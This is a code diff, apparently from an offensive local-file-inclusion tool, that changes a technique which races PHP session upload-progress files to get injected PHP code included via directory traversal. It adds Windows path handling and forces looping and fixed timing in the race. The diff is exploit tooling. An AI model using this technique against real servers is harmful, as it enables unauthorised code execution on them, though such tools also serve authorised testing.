@@ -38,8 +38,8 @@ class SessionUploadTechnique(BaseTechnique):
     ]
 
     SESSION_DIRS_WINDOWS = [
-        'C:/Windows/Temp',
         'C:/xampp/tmp',
+        'C:/Windows/Temp',
     ]
 
     MAX_ATTEMPTS = 400
@@ -96,11 +96,13 @@ class SessionUploadTechnique(BaseTechnique):
             session_dirs = [session_path]
         else:
             session_dirs = self._get_session_dirs()
-            self.logger.info(
-                "trying common session directories: "
-                + ', '.join(session_dirs))
 
         for s_dir in session_dirs:
+            dir_msg = f"trying session directory: {s_dir}"
+            if self._should_skip(dir_msg):
+                continue
+            self.logger.info(dir_msg)
+
             result = self._test_session(
                 parts, injection_index, http_method,
                 param_name, s_dir, cleanup_on, progress_name)
@@ -155,9 +157,13 @@ class SessionUploadTechnique(BaseTechnique):
         php_code = f'<?php echo "{marker}"; ?>'
 
         session_id = 'bttealfi' + random_string()
-        if self.config.found_move:
+        session_save_path = session_save_path.replace('\\', '/')
+        if self.config.found_absolute:
+            session_file = f'{session_save_path}/sess_{session_id}'
+        elif self.config.found_move:
             traversal = '../' * self.config.found_move
-            session_file = f'{traversal}{session_save_path.lstrip("/")}/sess_{session_id}'
+            rel_path = re.sub(r'^[A-Za-z]:[\\/]', '', session_save_path).lstrip('/')
+            session_file = f'{traversal}{rel_path}/sess_{session_id}'
         else:
             session_file = f'{session_save_path}/sess_{session_id}'
 
@@ -334,9 +340,7 @@ class SessionUploadTechnique(BaseTechnique):
         upload_started = threading.Event()
         upload_done = threading.Event()
 
-        chunk_delay = self.CHUNK_DELAY
-        if fast_network:
-            chunk_delay = 0.02
+        chunk_delay = 0.02
 
         def upload_worker():
             try:
@@ -376,8 +380,7 @@ class SessionUploadTechnique(BaseTechnique):
         t.start()
         upload_started.wait(timeout=3)
 
-        if fast_network:
-            time.sleep(0.3)
+        time.sleep(0.3)
 
         try:
             result = self._parallel_lfi(
@@ -385,7 +388,7 @@ class SessionUploadTechnique(BaseTechnique):
                 param_name, marker, extra=extra,
                 read_only_flag=read_only_flag,
                 stop_event=upload_done,
-                loop=fast_network)
+                loop=True)
         except KeyboardInterrupt:
             result = 'Q'
 
